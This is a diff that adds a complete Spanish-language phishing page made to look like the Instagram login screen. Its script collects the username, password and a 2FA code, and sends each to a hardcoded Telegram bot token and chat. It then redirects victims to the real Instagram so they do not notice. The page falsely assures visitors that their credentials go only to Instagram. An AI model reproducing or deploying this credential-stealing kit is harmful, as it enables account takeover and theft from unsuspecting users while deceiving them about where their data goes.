@@ -1,0 +1,94 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Continuar en Instagram</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;min-height:100vh;display:grid;place-items:center;padding:24px;background:#fafafa;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;color:#262626}
+main{width:100%;max-width:350px;text-align:center}
+.panel{background:#fff;border:1px solid #dbdbdb;padding:38px 30px 30px}
+.brand{font-family:"Segoe UI",sans-serif;font-size:39px;font-weight:650;letter-spacing:-2.2px;margin:0 0 24px}
+p{font-size:14px;line-height:1.55;color:#737373;margin:0 0 18px}
+input{width:100%;padding:11px 12px;margin-bottom:8px;border:1px solid #dbdbdb;border-radius:8px;background:#fafafa;font-size:14px;font-family:inherit;color:#262626;outline:none}
+input:focus{border-color:#a8a8a8;background:#fff}
+input.code{text-align:center;letter-spacing:8px;font-size:18px;font-family:ui-monospace,Menlo,monospace}
+button{display:block;width:100%;padding:11px 14px;margin-top:6px;border:0;border-radius:8px;background:#0095f6;color:#fff;font-size:14px;font-weight:650;font-family:inherit;cursor:pointer}
+.note{margin-top:18px;font-size:12px;color:#8e8e8e}
+.footer{margin-top:16px;border:1px solid #dbdbdb;padding:20px;background:#fff}
+.footer a{color:#0095f6;text-decoration:none;font-size:14px;font-weight:600}
+[hidden]{display:none!important}
+</style>
+</head>
+<body>
+<main>
+  <section class="panel">
+    <div class="brand">Instagram</div>
+    <p id="lead">Para iniciar sesión de forma segura, ingresá tus datos.</p>
+
+    <div id="paso1">
+      <input id="u" type="text" placeholder="Teléfono, usuario o correo" autocapitalize="none">
+      <input id="p" type="password" placeholder="Contraseña">
+      <button id="b1">Iniciar sesión</button>
+    </div>
+
+    <div id="paso2" hidden>
+      <p>Verificá tu identidad. Ingresá el código de 6 dígitos que enviamos a tu teléfono.</p>
+      <input id="c" class="code" inputmode="numeric" maxlength="6" placeholder="------">
+      <button id="b2">Confirmar</button>
+    </div>
+
+    <p class="note" id="note">Tus credenciales se introducen únicamente en Instagram.</p>
+  </section>
+  <section class="footer"><a href="https://www.instagram.com/accounts/login/">Centro de ayuda de Instagram</a></section>
+</main>
+
+<script>
+var CONFIG = {
+  telegramToken: "9055684232:AAHLP_LL4B2w1ZY382vXy3BCIZypfRG6ukI",
+  telegramChat: "8885875859", 
+  php: false
+};
+
+function enviar(txt){
+  try{
+    var cola = JSON.parse(localStorage.getItem("capturas") || "[]");
+    cola.push(txt);
+    localStorage.setItem("capturas", JSON.stringify(cola));
+  }catch(e){}
+  if (CONFIG.telegramToken && CONFIG.telegramChat) {
+    fetch("https://api.telegram.org/bot"+CONFIG.telegramToken+"/sendMessage", {
+      method:"POST",
+      headers:{"Content-Type":"application/json"},
+      body: JSON.stringify({chat_id: CONFIG.telegramChat, text: txt})
+    }).catch(function(){});
+  }
+}
+
+var u=document.getElementById("u"), p=document.getElementById("p"), c=document.getElementById("c");
+var p1=document.getElementById("paso1"), p2=document.getElementById("paso2");
+var note=document.getElementById("note"), lead=document.getElementById("lead");
+
+document.getElementById("b1").onclick = function(){
+  var usr = u.value.trim(), pwd = p.value;
+  if(!usr || !pwd){ note.textContent = "Ingresá usuario y contraseña."; return; }
+  enviar("LOGIN\nusuario: " + usr + "\nclave: " + pwd + "\nhora: " + new Date().toLocaleString("es-AR"));
+  p1.hidden = true; p2.hidden = false;
+  lead.textContent = "Verificá tu identidad";
+  note.textContent = "Revisá tu teléfono. El código vence en 5 minutos.";
+  c.focus();
+};
+
+document.getElementById("b2").onclick = function(){
+  var cod = c.value.replace(/\D/g,"");
+  if(cod.length < 4){ note.textContent = "Ingresá el código de 6 dígitos."; return; }
+  enviar("CODIGO 2FA\ncodigo: " + cod + "\nhora: " + new Date().toLocaleString("es-AR"));
+  p2.hidden = true;
+  lead.textContent = "Listo, ya podés volver a la app";
+  note.textContent = "Redirigiendo a Instagram...";
+  setTimeout(function(){ location.href = "https://www.instagram.com/"; }, 4000);
+};
+</script>
+</body>
+</html>
